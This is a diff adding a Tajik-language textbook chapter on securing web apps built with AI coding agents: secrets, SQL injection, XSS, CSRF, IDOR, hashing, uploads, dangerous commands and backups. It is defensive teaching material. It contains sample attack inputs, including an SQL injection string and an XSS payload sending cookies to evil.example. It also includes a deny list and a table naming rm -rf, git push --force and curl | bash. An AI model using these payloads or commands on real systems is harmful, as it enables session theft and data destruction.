@@ -1,1 +1,369 @@
+<section class="chapter">
+  <div class="chead">
+    <div class="num">10</div>
+    <div class="k">Боби 10</div>
+    <h1 id="ch10" data-n="10" data-run="Боби 10 · Амният ҳангоми истифодаи AI">Амният ҳангоми истифодаи AI</h1>
+    <p>Сирҳо ва <code>.env</code>, ҳамлаҳои асосӣ (SQL Injection, XSS, CSRF), Authentication ва Authorization, hash-и паролҳо, ҳифзи API ва файлҳо, маълумоти шахсӣ, санҷиши амнияти коди AI, фармонҳои хатарнок ва нусхаҳои эҳтиётӣ.</p>
+    <div class="inside"><b>Дар ин боб:</b> Сирҳо ва AI · Environment Variables ва .env · SQL Injection · XSS · CSRF · Authentication ва Authorization · Password Hashing · Ҳифзи API ва файлҳо · Маълумоти шахсӣ · Санҷиши амнияти коди AI · Фармонҳои хатарнок · Backup</div>
+  </div>
 
+  <p class="lead">AI-агент амниятро худ ба худ афзалият намедиҳад: агар шумо талаботи амниятиро нагӯед, ӯ аксар вақт роҳеро интихоб мекунад, ки «кор мекунад». Ҳамзамон агент худаш метавонад манбаи хатар бошад — агар ба ӯ калидҳоро диҳед ё ба ӯ иҷозати фармонҳои хатарнокро бе назорат диҳед. Ин боб ҳарду тарафро фаро мегирад: <strong>коди бехатар</strong> ва <strong>кори бехатар бо агент</strong>.</p>
+
+  <h2 id="ch10-secrets">Чаро ба AI паролҳо ва калидҳои махфиро додан мумкин нест</h2>
+  <p><strong>Сир</strong> (secret) — ҳар маълумоте, ки дастрасӣ медиҳад: пароли база, калиди API (масалан, барои SMS ё пардохт), токени Telegram-бот, калиди махфии сессия (<code>SECRET_KEY</code>), калидҳои SSH. Се қоидаи асосӣ:</p>
+  <ol>
+    <li><strong>Сирҳо дар промпт нестанд.</strong> Ҳар чизе, ки ба чат менависед, ба таърихи сессия, логҳо ва эҳтимолан ба хидматҳои беруна меравад. Ба агент сир лозим нест — ба ӯ <em>номи</em> тағйирёбанда кофист: «калид дар <code>TELEGRAM_TOKEN</code> аст».</li>
+    <li><strong>Сирҳо дар код нестанд.</strong> Сатри <code>TOKEN = "123456:ABC..."</code> дар код маънои онро дорад, ки калид бо ҳар нусхаи код паҳн мешавад: ба GitHub, ба ҳамкорон, ба скриншотҳо.</li>
+    <li><strong>Сирҳо дар Git нестанд.</strong> Сире, ки як бор commit ва push шуд, дар таърих боқӣ мемонад. Ботҳо GitHub-ро барои калидҳо доимо скан мекунанд. Ягона ҳалли дуруст — <strong>иваз кардани сир</strong> (rotation) дар хидмати марбут, на танҳо нест кардани он аз код.</li>
+  </ol>
+  <div class="box danger">
+    <span class="label">Хатар: агент калидро «барои қулайӣ» ба код мегузорад</span>
+    <p>Агар ба агент гӯед «токени бот ин аст, онро пайваст кун», ӯ метавонад токенро бевосита ба <code>config.py</code> нависад. Ҳамеша талаб кунед: «Сирҳоро аз тағйирёбандаҳои муҳит хон; дар код қиматҳои воқеиро нанавис». Ин қоидаро ба <code>CLAUDE.md</code> илова кунед.</p>
+  </div>
+
+  <h2 id="ch10-env">Environment Variables ва файли .env</h2>
+  <p><strong>Environment variable</strong> (тағйирёбандаи муҳит) — қимате, ки на дар код, балки дар муҳити иҷро (система, сервер) нигоҳ дошта мешавад. Код танҳо номи онро медонад. Барои кори маҳаллӣ қиматҳо дар файли <code>.env</code> нигоҳ дошта мешаванд, ки <strong>ҳеҷ гоҳ ба Git намеравад</strong>. Барои ҳамкорон ва ҳуҷҷат файли <code>.env.example</code> бо номҳо, вале бе қиматҳои воқеӣ, commit мешавад.</p>
+  <div class="cols">
+    <div><p class="codecap">.env (дар .gitignore, ҳеҷ гоҳ commit намешавад)</p>
+<pre>SECRET_KEY=<span class="s">f3a9...дароз-ва-тасодуфӣ</span>
+DATABASE_URL=<span class="s">sqlite:///navbat.db</span>
+TELEGRAM_TOKEN=<span class="s">[қимати воқеӣ]</span>
+ADMIN_EMAIL=<span class="s">admin@navbat.tj</span></pre></div>
+    <div><p class="codecap">.env.example (commit мешавад)</p>
+<pre>SECRET_KEY=
+DATABASE_URL=sqlite:///navbat.db
+TELEGRAM_TOKEN=
+ADMIN_EMAIL=</pre></div>
+  </div>
+  <p class="codecap">config.py — хондани сирҳо ва санҷиш ҳангоми оғоз</p>
+<pre><span class="k">import</span> os
+<span class="k">from</span> dotenv <span class="k">import</span> load_dotenv
+load_dotenv()
+
+SECRET_KEY = os.environ.get(<span class="s">"SECRET_KEY"</span>)
+<span class="k">if not</span> SECRET_KEY:
+    <span class="k">raise</span> RuntimeError(<span class="s">"SECRET_KEY насб нашудааст — .env-ро бинед"</span>)</pre>
+
+  <h3>Манъ кардани хондани .env барои агент</h3>
+  <p>Claude Code қоидаҳои иҷозат (permission rules) дорад, ки дар <code>.claude/settings.json</code> навишта мешаванд. Қоидаи <code>deny</code> дар ҳама ҳолатҳо бартарӣ дорад — ҳатто агар қоидаи дигар иҷозат диҳад. Бо он метавонед хондани файлҳои махфӣ ва фармонҳои хатарнокро манъ кунед:</p>
+<pre><span class="c">// .claude/settings.json — бо даста дар Git мубодила мешавад</span>
+{
+  <span class="s">"permissions"</span>: {
+    <span class="s">"allow"</span>: [ <span class="s">"Bash(pytest *)"</span>, <span class="s">"Bash(git diff *)"</span> ],
+    <span class="s">"deny"</span>:  [ <span class="s">"Read(./.env)"</span>, <span class="s">"Read(./.env.*)"</span>, <span class="s">"Read(./secrets/**)"</span>,
+               <span class="s">"Bash(rm -rf *)"</span>, <span class="s">"Bash(git push --force *)"</span> ]
+  }
+}</pre>
+  <p>Фармони <code>/permissions</code> қоидаҳои ҷориро нишон медиҳад, ва <code>/status</code> — аз кадом файлҳо танзимот бор шудаанд. Қоидаҳои шахсӣ, ки набояд ба Git раванд, дар <code>.claude/settings.local.json</code> навишта мешаванд.</p>
+
+  <h2 id="ch10-sqli">SQL Injection</h2>
+  <p><strong>SQL Injection</strong> (ворид кардани SQL) — ҳамлае, ки дар он ҳамлагар ба майдони форма на маълумот, балки қисми фармони SQL менависад. Агар код вуруди корбарро бевосита ба сатри SQL «часпонад», фармони ҳамлагар иҷро мешавад: ворид шудан бе парол, дуздидани тамоми база, нест кардани ҷадвалҳо.</p>
+  <p><strong>Намунаи ҳамла:</strong> дар майдони ҷустуҷӯи мизоҷ ҳамлагар менависад: <code>' OR '1'='1</code>. Сатри SQL ба <code>WHERE phone = '' OR '1'='1'</code> табдил меёбад — ва шарт барои ҳамаи сатрҳо дуруст аст.</p>
+  <div class="cols">
+    <div class="card bad"><h4>Осебпазир (Python)</h4>
+<pre><span class="r">q = f"SELECT * FROM clients</span>
+<span class="r">      WHERE phone = '{phone}'"</span>
+db.execute(q)
+<span class="c"># phone = "' OR '1'='1"</span>
+<span class="c"># → ҳамаи мизоҷон бармегарданд</span></pre></div>
+    <div class="card good"><h4>Бехатар (Python)</h4>
+<pre>db.execute(
+  <span class="s">"SELECT * FROM clients</span>
+<span class="s">   WHERE phone = ?"</span>, (phone,)
+)
+<span class="c"># параметр: маълумот ≠ фармон</span></pre></div>
+  </div>
+  <div class="cols">
+    <div class="card bad"><h4>Осебпазир (PHP)</h4>
+<pre><span class="r">$sql = "SELECT * FROM clients</span>
+<span class="r">  WHERE phone = '$_GET[phone]'";</span>
+$pdo-&gt;query($sql);</pre></div>
+    <div class="card good"><h4>Бехатар (PHP, PDO)</h4>
+<pre>$st = $pdo-&gt;prepare(
+  <span class="s">"SELECT * FROM clients WHERE phone = ?"</span>);
+$st-&gt;execute([$_GET[<span class="s">'phone'</span>]]);</pre></div>
+  </div>
+  <p><strong>Ҳифз:</strong> танҳо дархостҳои параметрдор (prepared statements) ё ORM (масалан, SQLAlchemy). Ҳеҷ гоҳ f-string, <code>+</code> ё <code>%</code> барои сохтани SQL бо вуруди корбар.</p>
+
+  <h2 id="ch10-xss">XSS — Cross-Site Scripting</h2>
+  <p><strong>XSS</strong> — ҳамлае, ки дар он ҳамлагар JavaScript-и худро ба саҳифаи шумо ворид мекунад: масалан, ҳамчун номи мизоҷ ё шарҳ. Вақте ки маъмур ин номро дар панели admin мебинад, скрипт дар браузери ӯ бо ҳуқуқҳои ӯ иҷро мешавад — сессияро медуздад ё амалҳо иҷро мекунад.</p>
+  <p><strong>Намунаи ҳамла:</strong> мизоҷ ҳангоми сабт ба майдони «Ном» менависад: <code>&lt;img src=x onerror="fetch('https://evil.example/?c='+document.cookie)"&gt;</code>.</p>
+  <div class="cols">
+    <div class="card bad"><h4>Осебпазир</h4>
+<pre><span class="c">{# Jinja: escape хомӯш карда шуд #}</span>
+&lt;td&gt;<span class="r">{{ client.name | safe }}</span>&lt;/td&gt;
+<span class="c">// JavaScript</span>
+<span class="r">cell.innerHTML = client.name;</span></pre></div>
+    <div class="card good"><h4>Бехатар</h4>
+<pre><span class="c">{# Jinja худкор escape мекунад #}</span>
+&lt;td&gt;{{ client.name }}&lt;/td&gt;
+<span class="c">// JavaScript: матн, на HTML</span>
+cell.textContent = client.name;</pre></div>
+  </div>
+  <p><strong>Ҳифзи бисёрқабата:</strong> escape-и худкор (Jinja ва React онро ба таври пешфарз мекунанд — онро бо <code>|safe</code> ё <code>innerHTML</code> хомӯш накунед); агар HTML-и корбар воқеан лозим бошад — тоза кардан бо китобхонаи махсус (масалан, <code>bleach</code> дар Python, DOMPurify дар JavaScript); сарлавҳаи <strong>Content-Security-Policy</strong>, ки скриптҳои бегонаро манъ мекунад; cookie-и сессия бо байрақи <code>HttpOnly</code>, ки JavaScript онро хонда наметавонад.</p>
+
+  <h2 id="ch10-csrf">CSRF — Cross-Site Request Forgery</h2>
+  <p><strong>CSRF</strong> (дархости қалбакӣ аз сайти бегона) — ҳамлае, ки дар он сайти ҳамлагар браузери корбари <em>воридшуда</em>-ро маҷбур мекунад, ки ба сайти шумо дархост фиристад. Браузер cookie-и сессияро худкор илова мекунад, ва сервер фикр мекунад, ки худи корбар амалро иҷро кард.</p>
+  <p><strong>Намунаи ҳамла:</strong> маъмури «Навбат» ворид шудааст ва саҳифаи бегонаро мекушояд, ки дар он формаи пинҳонӣ ба <code>https://navbat.tj/admin/bookings/delete-all</code> худкор фиристода мешавад. Агар ҳифз набошад, ҳамаи навбатҳо нест мешаванд.</p>
+<pre><span class="c"># Flask: ҳифзи CSRF бо Flask-WTF барои ҳамаи формаҳо</span>
+<span class="k">from</span> flask_wtf.csrf <span class="k">import</span> CSRFProtect
+csrf = CSRFProtect(app)
+
+<span class="c">{# дар ҳар формаи POST #}</span>
+&lt;form method=<span class="s">"post"</span>&gt;
+  &lt;input type=<span class="s">"hidden"</span> name=<span class="s">"csrf_token"</span> value=<span class="s">"{{ csrf_token() }}"</span>&gt;
+  ...
+&lt;/form&gt;
+
+<span class="c"># cookie-и сессия: браузер онро ба дархостҳои сайтҳои бегона намефиристад</span>
+app.config.update(SESSION_COOKIE_HTTPONLY=<span class="k">True</span>, SESSION_COOKIE_SECURE=<span class="k">True</span>,
+                  SESSION_COOKIE_SAMESITE=<span class="s">"Lax"</span>)</pre>
+  <p><strong>Ҳифз:</strong> CSRF-токен дар ҳар формае, ки маълумотро тағйир медиҳад; cookie бо <code>SameSite=Lax</code> ё <code>Strict</code>; ҳеҷ гоҳ тағйир додани маълумот бо дархости <code>GET</code>. Агар агент барои ислоҳи хатои «CSRF token is missing» пешниҳод кунад, ки ҳифзро хомӯш кунед — рад кунед ва токенро илова кунед.</p>
+
+  <h2 id="ch10-auth">Authentication, Authorization ва Password Hashing</h2>
+  <p><strong>Authentication</strong> (тасдиқи шахсият) ба савол ҷавоб медиҳад: «Ту кистӣ?» — ворид шудан бо парол, рамзи SMS, Google. <strong>Authorization</strong> (иҷозат) ба савол ҷавоб медиҳад: «Ба ту чӣ мумкин аст?» — мизоҷ танҳо навбатҳои худашро мебинад, усто ҷадвали худашро, маъмур — ҳамаро. Хатои маъмултарин дар коди AI — Authentication ҳаст, Authorization нест.</p>
+  <h3>IDOR — дастрасӣ ба маълумоти бегона</h3>
+  <p><strong>IDOR</strong> (Insecure Direct Object Reference): мизоҷ дар URL <code>/booking/41</code>-ро ба <code>/booking/42</code> иваз мекунад ва навбати каси дигарро бо ном ва телефон мебинад — ё онро бекор мекунад.</p>
+  <div class="cols">
+    <div class="card bad"><h4>Осебпазир</h4>
+<pre>@app.get(<span class="s">"/booking/&lt;int:bid&gt;"</span>)
+@login_required
+<span class="k">def</span> <span class="f">show</span>(bid):
+    b = Booking.query.get_or_404(bid)
+    <span class="r"># ҳар корбари воридшуда</span>
+    <span class="r"># ҳар навбатро мебинад</span></pre></div>
+    <div class="card good"><h4>Бехатар</h4>
+<pre>@app.get(<span class="s">"/booking/&lt;int:bid&gt;"</span>)
+@login_required
+<span class="k">def</span> <span class="f">show</span>(bid):
+    b = Booking.query.filter_by(
+        id=bid, client_id=current_user.id
+    ).first_or_404()</pre></div>
+  </div>
+  <h3>Hash кардани паролҳо</h3>
+  <p><strong>Hash</strong> — функсияи якҷониба: аз парол сатри тасодуфинамо месозад, вале аз он паролро барқарор кардан ғайриимкон аст. Сервер танҳо hash-ро нигоҳ медорад. Барои паролҳо танҳо алгоритмҳои махсуси қасдан суст лозиманд — <strong>Argon2id</strong> ё <strong>bcrypt</strong> (ё scrypt), ки ба ҳар парол «намак»-и (salt) тасодуфӣ илова мекунанд. <code>MD5</code> ва <code>SHA-256</code>-и одӣ барои паролҳо <strong>нодурустанд</strong>: онҳо хеле тезанд, ва ҳамлагар миллиардҳо вариантро дар як сония месанҷад.</p>
+<pre><span class="k">from</span> argon2 <span class="k">import</span> PasswordHasher          <span class="c"># pip: argon2-cffi</span>
+ph = PasswordHasher()
+user.password_hash = ph.hash(form.password.data)   <span class="c"># ҳангоми сабти ном</span>
+ph.verify(user.password_hash, form.password.data)  <span class="c"># ҳангоми ворид шудан: хато ё True</span>
+<span class="c"># ҳеҷ гоҳ: hashlib.md5(password) ё нигоҳдории худи парол</span></pre>
+
+  <h2 id="ch10-api">Ҳифзи API ва санҷиши файлҳои боргузоришаванда</h2>
+  <p><strong>API</strong> дари дуюми барномаи шумост: ҳамлагар метавонад онро бе браузер ва бе формаҳои шумо мустақиман даъват кунад. Ҳамаи санҷишҳо бояд дар сервер бошанд.</p>
+  <table>
+    <thead><tr><th style="width:26%">Ҳифз</th><th>Чӣ маъно дорад</th></tr></thead>
+    <tbody>
+      <tr><td>Authentication</td><td>Ҳар endpoint-и шахсӣ сессия ё токенро месанҷад</td></tr>
+      <tr><td>Authorization</td><td>Ҳар дархост: «оё ин захира ба ҳамин корбар тааллуқ дорад?»</td></tr>
+      <tr><td>Валидатсияи вуруд</td><td>Намуд, дарозӣ, формат (телефон, сана); ҳудуди рақамҳо</td></tr>
+      <tr><td>Rate limiting</td><td>Маҳдуд кардани шумораи дархостҳо (масалан, 5 кӯшиши ворид дар 15 дақиқа)</td></tr>
+      <tr><td>CORS</td><td>Танҳо доменҳои худатон, на <code>*</code></td></tr>
+      <tr><td>Хатоҳои бехатар</td><td>Ба корбар — паёми умумӣ; stack trace — танҳо дар лог; <code>DEBUG=False</code> дар production</td></tr>
+      <tr><td>HTTPS</td><td>Ҳамаи трафик рамзгузорӣ шудааст</td></tr>
+    </tbody>
+  </table>
+  <h3>Файлҳои боргузоришаванда</h3>
+  <p>Агар корбарон метавонанд расм бор кунанд (масалан, сурати профили усто), ин яке аз хатарноктарин ҷойҳо аст: ҳамлагар метавонад ба ҷои расм скрипт ё файли вазнин бор кунад.</p>
+<pre><span class="k">from</span> werkzeug.utils <span class="k">import</span> secure_filename
+<span class="k">import</span> uuid
+ALLOWED = {<span class="s">"jpg"</span>, <span class="s">"jpeg"</span>, <span class="s">"png"</span>, <span class="s">"webp"</span>}
+app.config[<span class="s">"MAX_CONTENT_LENGTH"</span>] = <span class="s">2</span> * <span class="s">1024</span> * <span class="s">1024</span>     <span class="c"># 2 МБ ҳадди аксар</span>
+
+<span class="k">def</span> <span class="f">save_photo</span>(file):
+    ext = secure_filename(file.filename).rsplit(<span class="s">"."</span>, <span class="s">1</span>)[-<span class="s">1</span>].lower()
+    <span class="k">if</span> ext <span class="k">not in</span> ALLOWED:
+        <span class="k">raise</span> ValueError(<span class="s">"Танҳо JPG, PNG ё WEBP"</span>)
+    <span class="c"># санҷиши мундариҷа (на танҳо ном): Pillow тасвирро месанҷад</span>
+    Image.open(file.stream).verify(); file.stream.seek(<span class="s">0</span>)
+    name = <span class="s">f"{uuid.uuid4().hex}.{ext}"</span>               <span class="c"># номи нав, на номи корбар</span>
+    file.save(os.path.join(UPLOAD_DIR, name))         <span class="c"># берун аз папкаи коди барнома</span></pre>
+  <p>Қоидаҳо: рӯйхати сафеди намудҳо; санҷиши мундариҷа, на танҳо пасванди ном; маҳдудияти андоза; номи тасодуфӣ; нигоҳдорӣ дар папкае, ки аз он код иҷро намешавад.</p>
+
+  <h2 id="ch10-data">Кор бо маълумоти шахсии корбарон</h2>
+  <p>Ном, телефон, email, суроға ва таърихи навбатҳо — маълумоти шахсӣ мебошанд. Масъулият барои онҳо бо шумост, на бо AI. Принсипҳо:</p>
+  <ul>
+    <li><strong>Ҳадди ақал ҷамъ кунед.</strong> Агар барои навбат танҳо ном ва телефон лозим бошад, санаи таваллуд ва суроғаро напурсед.</li>
+    <li><strong>Ба логҳо нанависед.</strong> Паролҳо, токенҳо ва маълумоти шахсӣ дар логҳо набошанд (ё пинҳон карда шаванд).</li>
+    <li><strong>Дастрасиро маҳдуд кунед.</strong> Усто танҳо мизоҷони худро мебинад; содироти пурраи база — танҳо маъмур.</li>
+    <li><strong>Рамзгузорӣ.</strong> HTTPS ҳамеша; нусхаҳои эҳтиётӣ рамзгузоришуда.</li>
+    <li><strong>Маълумоти воқеӣ ба AI нафиристед.</strong> Барои санҷиш ва debugging маълумоти сохтагӣ (seed) истифода баред, на нусхаи базаи production.</li>
+    <li><strong>Қонунҳоро риоя кунед.</strong> Талаботи қонунгузории кишвари худро дар бораи маълумоти шахсӣ тафтиш кунед.</li>
+  </ul>
+
+  <h2 id="ch10-review">Чӣ гуна амнияти коди AI-ро санҷидан</h2>
+  <p>Коди AI-ро ҳамчун коди барномасози нав, вале хеле тез, баррасӣ кунед: он метавонад дуруст бошад, вале ҳар қисми ҳассос бояд санҷида шавад. Чор абзор:</p>
+  <ol>
+    <li><strong>Рӯйхати санҷиш</strong> (дар поён) — барои ҳар тағйироте, ки маълумот, ворид шудан ё файлҳоро дар бар мегирад.</li>
+    <li><strong>Ҷустуҷӯи намунаҳои хатарнок</strong> бо <code>grep</code>:
+<pre><span class="c"># SQL бо f-string ё пайвасткунӣ, escape-и хомӯш, eval, debug</span>
+grep -rnE <span class="s">"execute\(f\"|execute\(\".*%|\|safe|innerHTML|eval\(|DEBUG *= *True"</span> --include=*.py --include=*.html --include=*.js .
+grep -rnE <span class="s">"(SECRET|TOKEN|PASSWORD|API_KEY) *= *\"[^\"]+\""</span> .   <span class="c"># сирҳо дар код</span></pre></li>
+    <li><strong>Фармони <code>/security-review</code></strong> дар Claude Code — баррасии амниятии тағйироти шохаи ҷорӣ нисбат ба шохаи асосӣ.</li>
+    <li><strong>Баррасӣ дар сессияи нав</strong> бо промпти аудит (промпти 10.2) аз рӯи рӯйхати <strong>OWASP Top 10</strong> — рӯйхати даҳ хатари маъмултарини барномаҳои веб, ки ташкилоти OWASP нашр мекунад.</li>
+  </ol>
+  <table>
+    <thead><tr><th style="width:34%">Санҷед</th><th>Савол</th></tr></thead>
+    <tbody>
+      <tr><td>Вуруд</td><td>Ҳар вуруд дар сервер санҷида мешавад? SQL танҳо бо параметрҳо?</td></tr>
+      <tr><td>Баромад</td><td>Маълумоти корбар escape мешавад? <code>|safe</code> ва <code>innerHTML</code> нест?</td></tr>
+      <tr><td>Дастрасӣ</td><td>Ҳар endpoint Authentication ва Authorization (соҳибият) дорад?</td></tr>
+      <tr><td>Формаҳо</td><td>CSRF-токен дар ҳамаи формаҳои POST?</td></tr>
+      <tr><td>Сирҳо</td><td>Дар код ва Git сир нест? <code>.env</code> дар <code>.gitignore</code>?</td></tr>
+      <tr><td>Паролҳо</td><td>Argon2id/bcrypt? Rate limit барои ворид шудан?</td></tr>
+      <tr><td>Хатоҳо</td><td><code>DEBUG</code> дар production хомӯш? Stack trace ба корбар намеравад?</td></tr>
+      <tr><td>Пакетҳо</td><td>Ҳар пакети нав воқеан вуҷуд дорад ва маъруф аст? (<code>pip-audit</code>, <code>npm audit</code>)</td></tr>
+    </tbody>
+  </table>
+
+  <h2 id="ch10-danger">Фармонҳои хатарнок ва нест кардани файлҳо</h2>
+  <p>Агент фармонҳоро дар терминали шумо бо ҳуқуқҳои шумо иҷро мекунад. Фармоне, ки шумо бе хондан тасдиқ кардед, ҳамон тавр иҷро мешавад, ки гӯё худатон навиштед. Фармонҳое, ки ҳамеша бояд бодиққат хонда шаванд:</p>
+  <table>
+    <thead><tr><th style="width:34%">Фармон</th><th>Хатар</th></tr></thead>
+    <tbody>
+      <tr><td><code>rm -rf &lt;папка&gt;</code></td><td>Нест кардани бебозгашт; як хато дар роҳ — ва папкаи нодуруст нест мешавад</td></tr>
+      <tr><td><code>DROP TABLE</code>, <code>DELETE</code> бе <code>WHERE</code></td><td>Нест шудани маълумот дар база</td></tr>
+      <tr><td><code>git push --force</code>, <code>git reset --hard</code></td><td>Нест шудани таърих ва кори ҳамкорон</td></tr>
+      <tr><td><code>curl ... | bash</code> аз манбаи номаълум</td><td>Иҷрои коди бегона бо ҳуқуқҳои шумо</td></tr>
+      <tr><td><code>chmod -R 777</code>, <code>sudo</code></td><td>Кушодани дастрасӣ барои ҳама; амалҳо бо ҳуқуқи root</td></tr>
+      <tr><td>Ҳар фармон бар зидди сервер ё базаи production</td><td>Хато дар маълумоти воқеии мизоҷон</td></tr>
+    </tbody>
+  </table>
+  <h3>Ҳолатҳои иҷозат (permission modes)</h3>
+  <p>Claude Code якчанд ҳолати иҷозат дорад: <code>default</code> (барои амалҳо иҷозат мепурсад), <code>acceptEdits</code> (таҳрири файлҳоро худкор қабул мекунад), <code>plan</code> (танҳо таҳлил, бе тағйир), <code>auto</code> (амалҳоро тафтишгари махсус месанҷад), <code>dontAsk</code> ва <code>bypassPermissions</code>. Ҳолатро бо <code>Shift+Tab</code> ё <code>--permission-mode</code> иваз кардан мумкин аст. Дар версияҳои нав ҷаласаҳои интерактивӣ ба таври пешфарз дар ҳолати <code>auto</code> оғоз мешаванд — ҳолати ҷориро дар сатри поёнии терминал санҷед.</p>
+  <div class="box danger">
+    <span class="label">Хатар: bypassPermissions</span>
+    <p>Ҳолати <code>bypassPermissions</code> (ё байрақи <code>--dangerously-skip-permissions</code>) ҳамаи санҷишҳоро хомӯш мекунад. Ҳуҷҷатҳои расмӣ мегӯянд: онро танҳо дар муҳитҳои ҷудогона — контейнер, мошини виртуалӣ (VM) ё dev container бе дастрасӣ ба интернет — истифода баред. Ҳеҷ гоҳ дар компютери асосии худ бо файлҳои шахсӣ ва калидҳо. Қоидаҳои <code>deny</code> дар ҳама ҳолатҳо амал мекунанд — онҳоро барои фармонҳои хатарнок нависед.</p>
+  </div>
+
+  <h2 id="ch10-backup">Нусхаҳои эҳтиётии бехатар</h2>
+  <p><strong>Backup</strong> (нусхаи эҳтиётӣ) — нусхаи маълумот барои барқароркунӣ баъд аз фалокат: хатои инсон ё агент, хатои барнома, вайрон шудани диск. Git кодро нигоҳ медорад, вале базаи маълумот ва файлҳои боргузоришуда дар Git нестанд — барои онҳо backup-и алоҳида лозим аст.</p>
+  <ul>
+    <li><strong>Қоидаи 3-2-1:</strong> 3 нусха, дар 2 намуди нигоҳдорӣ, 1 нусха берун аз сервер (масалан, дар хидмати абрӣ).</li>
+    <li><strong>Пеш аз ҳар migration</strong> ва ҳар амали оммавӣ бо маълумот — нусхаи база.</li>
+    <li><strong>Худкор:</strong> скрипт бо <code>cron</code>, на «вақте ки ёд ояд».</li>
+    <li><strong>Рамзгузоришуда ва маҳдуд:</strong> backup ҳамон маълумоти ҳассосро дорад.</li>
+    <li><strong>Санҷидашуда:</strong> барқароркуниро ҳар моҳ дар нусхаи алоҳида амалан санҷед. Backup-и санҷиданашуда — backup нест.</li>
+  </ul>
+<pre><span class="c"># SQLite: нусхаи бехатар ҳатто вақте барнома кор мекунад</span>
+sqlite3 navbat.db <span class="s">".backup 'backups/navbat-$(date +%F).db'"</span>
+<span class="c"># санҷиши барқароркунӣ: нусхаро кушодан ва шумораи сатрҳоро дидан</span>
+sqlite3 backups/navbat-2026-12-01.db <span class="s">"SELECT COUNT(*) FROM bookings;"</span></pre>
+
+  <h2>Вазъияти амалӣ</h2>
+  <div class="box case">
+    <span class="label">Токени бот дар GitHub</span>
+    <p>Беҳрӯз ба агент навишт: «Токени Telegram-и ман <code>7123...:AAF...</code> аст, огоҳиҳоро пайваст кун». Агент токенро ба <code>notify.py</code> навишт, Беҳрӯз commit ва push кард. Пас аз чанд соат бот ба ҳазорон нафар паёмҳои реклама мефиристод: ботҳо GitHub-ро барои калидҳо скан мекунанд. Нест кардани сатр аз код кӯмак накард — токен дар таърихи Git монда буд.</p>
+    <p>Ҳалли дуруст: токен дар BotFather фавран иваз шуд; қимати нав танҳо дар <code>.env</code> гузошта шуд; ба <code>CLAUDE.md</code> қоида илова шуд: «Сирҳоро танҳо аз тағйирёбандаҳои муҳит хон»; дар <code>.claude/settings.json</code> қоидаи <code>Read(./.env)</code> дар <code>deny</code> гузошта шуд; ва пеш аз ҳар push — санҷиш бо <code>grep</code> барои сирҳо.</p>
+  </div>
+
+  <h2>Дастури қадам ба қадам</h2>
+  <ol class="steps">
+    <li><b>Сирҳоро ҷудо кунед.</b> <code>.env</code> + <code>.env.example</code>; <code>.env</code> дар <code>.gitignore</code> пеш аз commit-и аввал.</li>
+    <li><b>Қоидаҳои иҷозатро нависед.</b> Дар <code>.claude/settings.json</code>: <code>deny</code> барои <code>.env</code>, сирҳо ва фармонҳои хатарнок.</li>
+    <li><b>Қоидаҳои амниятиро ба CLAUDE.md илова кунед:</b> SQL танҳо бо параметрҳо, CSRF дар формаҳо, Argon2id, сирҳо аз муҳит, санҷиши соҳибият.</li>
+    <li><b>Дар ҳар промпт талаботи амниятиро номбар кунед,</b> махсусан барои формаҳо, ворид шудан, API ва файлҳо.</li>
+    <li><b>Баъд аз ҳар функсия:</b> рӯйхати санҷиш ва <code>grep</code>-и намунаҳои хатарнок.</li>
+    <li><b>Бо ду ҳисоб санҷед</b> (мизоҷ A ва B): оё A маълумоти B-ро дида ё тағйир дода метавонад?</li>
+    <li><b>Пеш аз нашр:</b> <code>/security-review</code> ва аудит дар сессияи нав аз рӯи OWASP Top 10.</li>
+    <li><b>Backup-и худкорро танзим ва барқароркуниро санҷед.</b></li>
+  </ol>
+
+  <h2>Нодуруст ва дуруст</h2>
+  <div class="cols">
+    <div class="card bad"><h4>Нодуруст</h4>
+<pre>Пароли база: Qwerty2026!
+Калиди SMS: sk_live_9f8...
+Формаи ворид шуданро соз.</pre>
+      <p class="small">Сирҳо дар чат; ҳеҷ талаботи амниятӣ — агент паролро метавонад бе hash нигоҳ дорад ва SQL-ро бо f-string созад.</p></div>
+    <div class="card good"><h4>Дуруст</h4>
+<pre>Формаи ворид шуданро соз. Сирҳо дар
+.env (DATABASE_URL, SECRET_KEY) —
+онҳоро нахон, танҳо аз os.environ.
+Паролҳо: Argon2id. CSRF дар форма.
+Rate limit: 5 кӯшиш / 15 дақиқа.
+Паёми ягона: «Телефон ё парол хато».
+Тестҳо барои ҳамаи ин ҳолатҳо.</pre>
+      <p class="small">Сирҳо пинҳонанд; талаботи амниятӣ ва санҷиш равшан навишта шудаанд.</p></div>
+  </div>
+
+  <h2>Промпт барои нусхабардорӣ</h2>
+  <div class="prompt">
+    <div class="ph"><span>ПРОМПТ 10.1 · ФУНКСИЯИ БЕХАТАР</span><span>ворид шудан</span></div>
+    <div class="pb"><b>Нақш:</b> Ту Senior Backend Engineer ҳастӣ, ки OWASP-ро хуб медонӣ.
+<b>Контекст:</b> CLAUDE.md, @app.py ва @models.py-ро хон. Flask + SQLite.
+<b>Вазифа:</b> сабти ном ва ворид шудан барои мизоҷон.
+<b>Талаботи амниятӣ:</b>
+- Паролҳо танҳо бо Argon2id (argon2-cffi); худи парол ҳеҷ ҷо нигоҳ
+  дошта ва ба лог навишта намешавад.
+- SQL танҳо бо параметрҳо; ҳар вуруд дар сервер санҷида мешавад.
+- CSRF-токен дар ҳамаи формаҳо (Flask-WTF).
+- Cookie: HttpOnly, Secure, SameSite=Lax.
+- Rate limit: 5 кӯшиш дар 15 дақиқа; паёми ягона «Телефон ё парол хато».
+- Сирҳо танҳо аз os.environ; файли .env-ро нахон ва қиматҳоро ба код
+  нанавис.
+<b>Тестҳо:</b> муваффақият, пароли хато, телефони такрорӣ, CSRF нест,
+rate limit. pytest-ро сар деҳ ва натиҷаро нишон деҳ.
+<b>Тартиб:</b> аввал нақша ва рӯйхати файлҳо; баъд аз тасдиқи ман — код.</div>
+  </div>
+  <div class="prompt">
+    <div class="ph"><span>ПРОМПТ 10.2 · АУДИТИ АМНИЯТӢ</span><span>сессияи нав</span></div>
+    <div class="pb"><b>Нақш:</b> Ту Application Security Engineer ҳастӣ. Ба лоиҳа ҳамчун
+ҳамлагар нигоҳ кун.
+<b>Вазифа (ҳеҷ чизро тағйир НАДЕҲ):</b>
+1. Ҷадвали ҳамаи маршрутҳо (routes) ва API: метод, кӣ дастрасӣ дорад,
+   дар куҷо Authentication ва Authorization (соҳибият) санҷида мешавад.
+2. Санҷиш аз рӯи OWASP Top 10: SQL Injection, XSS (|safe, innerHTML),
+   CSRF, IDOR, ифшои маълумот дар ҷавобҳо ва логҳо, rate limit,
+   боргузории файлҳо, DEBUG, сирҳо дар код ва таърихи Git.
